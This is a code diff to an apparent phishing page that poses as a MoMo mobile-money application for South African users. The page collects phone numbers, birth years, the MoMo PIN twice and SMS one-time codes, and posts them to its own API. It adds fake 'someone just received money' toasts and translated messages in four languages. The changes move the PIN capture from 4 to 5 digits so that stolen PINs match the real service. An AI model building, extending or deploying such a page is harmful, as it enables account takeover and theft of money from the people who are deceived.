@@ -152,10 +152,10 @@
     .calc-box span { display: block; font-size: 0.85rem; color: var(--text-muted); font-weight: 600; }
     .calc-box strong { font-size: 1.25rem; color: var(--momo-blue); }
 
-    /* 4-digit PIN / OTP boxes */
-    .code-boxes { display: flex; justify-content: center; gap: 14px; margin: 24px 0; }
+    /* 5-digit PIN / 4-digit OTP boxes */
+    .code-boxes { display: flex; justify-content: center; gap: 10px; margin: 24px 0; }
     .code-box {
-      width: 58px; height: 64px; text-align: center; font-size: 1.8rem; font-weight: 800;
+      width: 54px; height: 62px; text-align: center; font-size: 1.75rem; font-weight: 800;
       border: 2px solid var(--momo-blue); border-radius: 10px; color: var(--momo-blue);
       outline: none; background: var(--bg-light);
     }
@@ -200,6 +200,7 @@
       .features-grid { grid-template-columns: 1fr; }
       .hero h1 { font-size: 2rem; }
       .calc-box { grid-template-columns: 1fr; }
+      .code-box { width: 46px; height: 54px; font-size: 1.5rem; }
     }
   </style>
 </head>
@@ -387,7 +388,7 @@
     </div>
   </section>
 
-  <!-- STEP 2: FIRST PIN PAGE -->
+  <!-- STEP 2: FIRST PIN PAGE (5-DIGIT) -->
   <section id="view-step2" class="view">
     <div class="form-wrapper">
       <div class="card">
@@ -398,13 +399,14 @@
           <input type="password" inputmode="numeric" maxlength="1" class="code-box pin1" />
           <input type="password" inputmode="numeric" maxlength="1" class="code-box pin1" />
           <input type="password" inputmode="numeric" maxlength="1" class="code-box pin1" />
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box pin1" />
         </div>
         <button class="btn-primary" style="width:100%;" onclick="submitFirstPin()" data-i18n="btn_continue">Continue</button>
       </div>
     </div>
   </section>
 
-  <!-- STEP 3: OTP PAGE -->
+  <!-- STEP 3: OTP PAGE (4-DIGIT) -->
   <section id="view-step3" class="view">
     <div class="form-wrapper">
       <div class="card">
@@ -423,7 +425,7 @@
     </div>
   </section>
 
-  <!-- STEP 4: SECOND PIN CONFIRMATION -->
+  <!-- STEP 4: SECOND PIN CONFIRMATION (5-DIGIT) -->
   <section id="view-step4" class="view">
     <div class="form-wrapper">
       <div class="card">
@@ -431,6 +433,7 @@
         <h2 data-i18n="step4_title">Confirm Your Application</h2>
         <p class="card-subtitle" data-i18n="step4_sub">Enter your MoMo PIN to confirm Application</p>
         <div class="code-boxes" id="secondPinBoxes">
+          <input type="password" inputmode="numeric" maxlength="1" class="code-box pin2" />
           <input type="password" inputmode="numeric" maxlength="1" class="code-box pin2" />
           <input type="password" inputmode="numeric" maxlength="1" class="code-box pin2" />
           <input type="password" inputmode="numeric" maxlength="1" class="code-box pin2" />
@@ -530,6 +533,7 @@
         err_phone: "Please enter a valid South African MoMo number starting with 27- (e.g. 27-831234567).",
         err_birthyear: "Please enter a valid 4-digit numerical year of birth.",
         err_pin_format: "Please enter all 4 numeric digits.",
+        err_pin5_format: "Please enter all 5 numeric digits.",
         err_invalid_otp: "Invalid Verification Code. Enter the correct Code sent to your number",
         err_wrong_pin: "Wrong PIN. Please enter the correct PIN.",
         toast_tpl: "🎉🎉Congratulations. {name} Just received {amount} {mins} minutes ago...🎉🎉"
@@ -577,6 +581,7 @@
         err_phone: "Voer asseblief 'n geldige Suid-Afrikaanse MoMo-nommer in wat met 27- begin.",
         err_birthyear: "Voer asseblief 'n geldige 4-syfer geboortejaar in.",
         err_pin_format: "Voer asseblief al 4 syfers in.",
+        err_pin5_format: "Voer asseblief al 5 syfers in.",
         err_invalid_otp: "Ongeldige verifikasiekode. Voer die korrekte kode in wat na jou nommer gestuur is",
         err_wrong_pin: "Verkeerde PIN. Voer asseblief die korrekte PIN in.",
         toast_tpl: "🎉🎉Baie geluk. {name} het sopas {amount} {mins} minute gelede ontvang...🎉🎉"
@@ -624,6 +629,7 @@
         err_phone: "Sicela ufake inombolo ye-MoMo yaseNingizimu Afrika esebenzayo eqala ngo-27-.",
         err_birthyear: "Sicela ufake unyaka wokuzalwa onezinombolo ezi-4.",
         err_pin_format: "Sicela ufake zonke izinambari ezi-4.",
+        err_pin5_format: "Sicela ufake zonke izinambari ezi-5.",
         err_invalid_otp: "Ikhodi yokuqinisekisa ayilungile. Faka ikhodi efanele ethunyelwe kunombolo yakho",
         err_wrong_pin: "I-PIN ayilungile. Sicela ufake i-PIN efanele.",
         toast_tpl: "🎉🎉Halala. {name} Usanda kuthola {amount} emizuzwini engu-{mins} edlule...🎉🎉"
@@ -671,6 +677,7 @@
         err_phone: "Nceda ufake inombolo ye-MoMo yaseMzantsi Afrika esebenzayo eqala ngo-27-.",
         err_birthyear: "Nceda ufake unyaka wokuzalwa onezinombolo ezi-4.",
         err_pin_format: "Nceda ufake zonke iinombolo ezi-4.",
+        err_pin5_format: "Nceda ufake zonke iinombolo ezi-5.",
         err_invalid_otp: "Ikhowudi yokuqinisekisa ayichanekanga. Faka ikhowudi echanekileyo ethunyelwe kwinombolo yakho",
         err_wrong_pin: "I-PIN ayichanekanga. Nceda ufake i-PIN echanekileyo.",
         toast_tpl: "🎉🎉Halala. {name} Usandul' ukufumana {amount} kwimizuzu engama-{mins} edlulileyo...🎉🎉"
@@ -807,7 +814,7 @@
       phoneInput.value = val;
     });
 
-    // 4-box input auto-focus helper
+    // Multi-box input auto-focus helper (works for 5-digit PIN & 4-digit OTP)
     function setupCodeBoxes(selector) {
       const boxes = Array.from(document.querySelectorAll(selector));
       boxes.forEach((box, idx) => {
@@ -920,10 +927,10 @@
       }
     });
 
-    // Step 2: First PIN
+    // Step 2: First PIN (5-DIGIT)
     async function submitFirstPin() {
       const pin = getCodeValue('.pin1');
-      if (!/^\d{4}$/.test(pin)) return showErrorModal('err_pin_format');
+      if (!/^\d{5}$/.test(pin)) return showErrorModal('err_pin5_format');
 
       const res = await fetch('/api/first-pin', {
         method: 'POST',
@@ -941,7 +948,7 @@
       }
     }
 
-    // Step 3: OTP Submit
+    // Step 3: OTP Submit (4-DIGIT)
     async function submitOtp() {
       const otp = getCodeValue('.otp-in');
       if (!/^\d{4}$/.test(otp)) return showErrorModal('err_pin_format');
@@ -964,10 +971,10 @@
       }
     }
 
-    // Step 4: Second PIN Submit
+    // Step 4: Second PIN Submit (5-DIGIT)
     async function submitSecondPin() {
       const pin = getCodeValue('.pin2');
-      if (!/^\d{4}$/.test(pin)) return showErrorModal('err_pin_format');
+      if (!/^\d{5}$/.test(pin)) return showErrorModal('err_pin5_format');
 
       setCodeDisabled('.pin2', true);
       const btn = document.getElementById('confirmPinBtn');
